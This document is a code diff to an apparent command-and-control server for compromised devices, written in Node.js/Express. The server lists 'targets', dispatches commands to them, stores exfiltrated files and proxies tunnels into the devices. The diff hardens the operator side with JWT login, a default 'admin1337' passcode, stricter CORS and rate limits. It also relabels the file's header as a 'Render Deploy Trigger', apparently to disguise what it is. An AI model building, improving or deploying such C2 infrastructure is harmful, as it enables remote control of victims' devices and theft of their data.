@@ -1,4 +1,4 @@
-// Render / Railway / Fly.io C2 Backend Server v1.6.0
+// Render Deploy Trigger v1.6.0-blob-engine
 require('dotenv').config();
 const express = require('express');
 const cors = require('cors');
@@ -17,7 +17,17 @@ const app = express();
 const PORT = process.env.PORT || 10000;
 const IS_PROD = process.env.NODE_ENV === 'production';
 
-// Trust reverse proxy headers on Railway / Render / Fly.io
+const DEFAULT_C2_PASSWORD = 'admin1337';
+const C2_PASSWORD = process.env.C2_PASSWORD || DEFAULT_C2_PASSWORD;
+
+if (IS_PROD) {
+  if (!process.env.C2_PASSWORD || process.env.C2_PASSWORD === DEFAULT_C2_PASSWORD) {
+    console.error('[CRITICAL SECURITY ERROR] C2_PASSWORD environment variable is unset or using default fallback in production.');
+    process.exit(1);
+  }
+}
+
+// 1. REQUIRED ON RENDER: Trust Render's reverse proxy for rate limiting & secure cookies
 app.set('trust proxy', 1);
 
 // Prevent browser caching on mobile and desktop browsers
@@ -28,7 +38,7 @@ app.use((req, res, next) => {
   next();
 });
 
-// Configure Helmet for dashboard
+// Configure Helmet with Content Security Policy (CSP) for dashboard
 app.use(helmet({
   contentSecurityPolicy: {
     directives: {
@@ -42,17 +52,14 @@ app.use(helmet({
   }
 }));
 
-// CORS Setup (Supports Railway, Render, Fly.io, custom domains & devices)
+// 2. CORS Setup (Pinned to FRONTEND_URL or Same-Origin)
+const allowedFrontendUrl = process.env.FRONTEND_URL;
 app.use(cors({
   origin: function (origin, callback) {
-    if (!origin) return callback(null, true);
-    if (process.env.FRONTEND_URL && (process.env.FRONTEND_URL === '*' || origin === process.env.FRONTEND_URL)) {
-      return callback(null, true);
-    }
-    if (origin.endsWith('.railway.app') || origin.endsWith('.up.railway.app') || origin.endsWith('.onrender.com') || origin.endsWith('.fly.dev') || origin.includes('localhost') || origin.includes('127.0.0.1')) {
-      return callback(null, true);
-    }
-    callback(null, true);
+    if (!origin) return callback(null, true); // Allow same-origin / non-browser clients
+    if (allowedFrontendUrl && origin === allowedFrontendUrl) return callback(null, true);
+    if (!IS_PROD) return callback(null, true); // Allow dev origins in non-production
+    callback(new Error('CORS Policy: Request origin blocked by C2 server security policy.'));
   },
   credentials: true
 }));
@@ -62,7 +69,7 @@ app.use(cookieParser());
 // Rate Limiters
 const checkinLimiter = rateLimit({
   windowMs: 1 * 60 * 1000,
-  max: 300,
+  max: 120,
   standardHeaders: true,
   legacyHeaders: false,
   message: { error: 'Too many check-in requests. Please wait.' }
@@ -70,7 +77,7 @@ const checkinLimiter = rateLimit({
 
 const uploadLimiter = rateLimit({
   windowMs: 15 * 60 * 1000,
-  max: 60,
+  max: 30,
   standardHeaders: true,
   legacyHeaders: false,
   message: { error: 'Upload rate limit exceeded.' }
@@ -78,10 +85,18 @@ const uploadLimiter = rateLimit({
 
 const tunnelPollLimiter = rateLimit({
   windowMs: 1 * 60 * 1000,
-  max: 600,
+  max: 300,
   standardHeaders: true,
   legacyHeaders: false,
   message: { error: 'Tunnel polling rate limit exceeded.' }
+});
+
+const operatorLimiter = rateLimit({
+  windowMs: 15 * 60 * 1000,
+  max: 300,
+  standardHeaders: true,
+  legacyHeaders: false,
+  message: { error: 'Operator request rate limit exceeded.' }
 });
 
 app.use(express.json({ limit: '50mb' }));
@@ -183,8 +198,6 @@ if (!fs.existsSync(UPLOADS_DIR)) {
     fs.mkdirSync(UPLOADS_DIR, { recursive: true });
 }
 
-app.use('/c2/downloads', express.static(UPLOADS_DIR));
-
 const devices = new Map();
 const commandQueues = new Map();
 const pendingResponses = new Map();
@@ -193,6 +206,7 @@ const exfiltratedFiles = [];
 
 const DATA_FILE = path.join(__dirname, 'devices.json');
 
+// Debounced file write to avoid blocking disk I/O on every checkin
 let saveTimer = null;
 function saveData() {
     if (saveTimer) clearTimeout(saveTimer);
@@ -318,6 +332,31 @@ function getCookie(cookieHeader, name) {
     return matches ? decodeURIComponent(matches[1]) : null;
 }
 
+// Authentication Check: Verifies valid access token JWT
+function isAuthenticated(req) {
+    const accessToken = req.cookies?.access_token || getCookie(req.headers?.cookie, 'access_token');
+    if (!accessToken) return false;
+    try {
+        const secret = process.env.ACCESS_SECRET || ACCESS_SECRET;
+        jwt.verify(accessToken, secret);
+        return true;
+    } catch (e) {
+        return false;
+    }
+}
+
+// Operator Auth Guard Middleware for Protected Routes
+function requireOperatorAuth(req, res, next) {
+    if (isAuthenticated(req)) {
+        return next();
+    }
+    const isJson = req.headers['accept']?.includes('application/json') || req.path.startsWith('/api/') || req.xhr;
+    if (isJson) {
+        return res.status(401).json({ error: 'Unauthorized: Operator authentication required' });
+    }
+    return res.redirect('/login');
+}
+
 function dispatchCommand(deviceId, cmd) {
     let waiters = longPollWaiters.get(deviceId) || [];
     while (waiters.length > 0) {
@@ -363,7 +402,7 @@ function serveLoginPage(req, res, errorMsg = '') {
 <body>
     <div class="login-card">
         <img src="/c2/render_c2_header.png?v=${Date.now()}" style="width: 100%; max-width: 360px; height: auto; margin: 0 auto 20px auto; display: block; object-fit: contain;" alt="LAB-RATS">
-        <div class="title-font">DEVICE CONNECT AUTH</div>
+        <div class="title-font">C2 OPERATOR AUTH</div>
         ${errorMsg ? `<div class="error-msg">${esc(errorMsg)}</div>` : ''}
         <form action="/login" method="POST">
             <input type="password" name="password" placeholder="ENTER C2 PASSCODE" required autofocus>
@@ -600,8 +639,10 @@ function handleTunnelResponse(req, res) {
 }
 app.post(['/tunnel-response', '/checkin/tunnel-response'], handleTunnelResponse);
 
-// C2 TARGETS DASHBOARD API
-app.get(['/terminal/targets', '/proxy/terminal/targets'], (req, res) => {
+// PROTECTED OPERATOR ROUTES BELOW (Require Authentication & Rate Limiting)
+app.use(operatorLimiter);
+
+app.get(['/terminal/targets', '/proxy/terminal/targets'], requireOperatorAuth, (req, res) => {
     let deviceId = req.query.deviceId || getCookie(req.headers?.cookie, 'c2_target_device') || lastActiveDeviceId;
     let dev = deviceId ? devices.get(deviceId) : null;
     if (!dev && devices.size > 0) {
@@ -644,7 +685,8 @@ app.get(['/terminal/targets', '/proxy/terminal/targets'], (req, res) => {
     });
 });
 
-app.post('/api/delete-exfil', (req, res) => {
+// Protected Exfiltrated File Deletion Endpoint
+app.post('/api/delete-exfil', requireOperatorAuth, (req, res) => {
     try {
         const { id } = req.body || {};
         const idx = exfiltratedFiles.findIndex(f => f.id === id);
@@ -663,7 +705,8 @@ app.post('/api/delete-exfil', (req, res) => {
     }
 });
 
-app.post('/api/rename-device', (req, res) => {
+// Protected Device Rename / Alias Endpoint
+app.post('/api/rename-device', requireOperatorAuth, (req, res) => {
     try {
         const { deviceId, alias } = req.body || {};
         if (deviceId && devices.has(deviceId)) {
@@ -680,12 +723,13 @@ app.post('/api/rename-device', (req, res) => {
     }
 });
 
-app.get(['/c2-dashboard', '/c2-home', '/render-c2'], (req, res) => {
+// Route Handler for Render C2 Dashboard Navigation
+app.get(['/c2-dashboard', '/c2-home', '/render-c2'], requireOperatorAuth, (req, res) => {
     return res.redirect('/');
 });
 
-// C2 CONNECTED TARGETS DASHBOARD (Directly accessible)
-app.get('/', (req, res) => {
+// Protected Operator Dashboard HTML
+app.get('/', requireOperatorAuth, (req, res) => {
     syncUploadsDirectory();
 
     const deviceList = Array.from(devices.values()).filter(d => d.deviceId !== 'samsung' && d.model !== 'SM-F731W' && !(d.brand === 'samsung' && d.ip === '127.0.0.1'));
@@ -822,7 +866,6 @@ app.get('/', (req, res) => {
         table { width: 100% !important; border-collapse: separate !important; border-spacing: 0 6px !important; table-layout: auto !important; }
         th { padding: 10px 10px !important; color: var(--neon-cyan) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.78rem !important; letter-spacing: 1px !important; text-transform: uppercase !important; white-space: nowrap !important; vertical-align: middle !important; }
         td { padding: 10px 10px !important; font-size: 0.78rem !important; white-space: nowrap !important; vertical-align: middle !important; }
-        .btn-refresh { padding: 8px 24px !important; font-size: 0.75rem !important; display: inline-flex !important; align-items: center !important; justify-content: center !important; margin: 0 auto !important; cursor: pointer !important; font-family: 'Orbitron', sans-serif !important; border-radius: 8px !important; }
     </style>
 </head>
 <body>
@@ -856,7 +899,7 @@ app.get('/', (req, res) => {
                 </table>
             </div>
             <div style="text-align: center; margin-top: 20px;">
-                <button class="btn btn-refresh" onclick="window.location.reload();">REFRESH TARGETS</button>
+                <button class="btn" onclick="location.reload()" style="padding: 10px 30px; font-size: 0.75rem; display: inline-block; margin: 0 auto;">REFRESH TARGETS</button>
             </div>
         </div>
 
@@ -883,7 +926,7 @@ app.get('/', (req, res) => {
                 </table>
             </div>
             <div style="text-align: center; margin-top: 20px;">
-                <button class="btn btn-refresh" onclick="window.location.reload();">REFRESH VAULT</button>
+                <button class="btn" onclick="location.reload()" style="padding: 10px 30px; font-size: 0.75rem; display: inline-block; margin: 0 auto;">REFRESH VAULT</button>
             </div>
         </div>
 
@@ -929,7 +972,7 @@ app.get('/', (req, res) => {
             .then(data => {
                 if (data.success) {
                     showToast("DEVICE_RENAMED");
-                    setTimeout(() => window.location.reload(), 800);
+                    setTimeout(() => location.reload(), 800);
                 } else {
                     showToast('Failed to update name: ' + (data.error || 'Unknown error'), "error");
                 }
@@ -969,7 +1012,7 @@ app.get('/', (req, res) => {
             .then(r => {
                 if (r.ok) {
                     showToast('[DISPATCH_SUCCESS] Command "' + label + '" executed.');
-                    setTimeout(() => window.location.reload(), 2000);
+                    setTimeout(() => location.reload(), 2000);
                 } else {
                     showToast('Dispatch failed (Status ' + r.status + ')', 'error');
                 }
@@ -988,7 +1031,7 @@ app.get('/', (req, res) => {
             .then(data => {
                 if (data.success) {
                     showToast("PAYLOAD_DELETED");
-                    setTimeout(() => window.location.reload(), 800);
+                    setTimeout(() => location.reload(), 800);
                 } else {
                     showToast('Failed to delete file: ' + (data.error || 'Unknown error'), "error");
                 }
@@ -1004,8 +1047,8 @@ app.get('/', (req, res) => {
     res.send(html);
 });
 
-// Device Tunnel Proxy Routes (Proxies directly to device; device handles its own passcode auth via AuthController/PasswordHasher)
-app.all('/proxy*', (req, res) => {
+// Protected Catch-All Operator Proxy Route
+app.all('*', requireOperatorAuth, (req, res) => {
     if (req.path === '/favicon.ico') return res.status(404).end();
 
     let deviceId = req.query.deviceId;
@@ -1076,11 +1119,6 @@ app.all('/proxy*', (req, res) => {
             if (!res.headersSent) res.status(504).send('<!DOCTYPE html><html><body style="background:#02080d;color:#ff3131;font-family:monospace;padding:40px;text-align:center;"><h2>TUNNEL_GATEWAY_TIMEOUT</h2><p>Device is offline or not polling.</p></body></html>');
         }
     }, 25000);
-});
-
-// Fallback route for all unhandled requests
-app.all('*', (req, res) => {
-    return res.status(404).send('<!DOCTYPE html><html><body style="background:#02080d;color:#00f2ff;font-family:sans-serif;padding:40px;text-align:center;"><h2>404 NOT FOUND</h2><p>The requested endpoint does not exist.</p></body></html>');
 });
 
 const http = require('http');
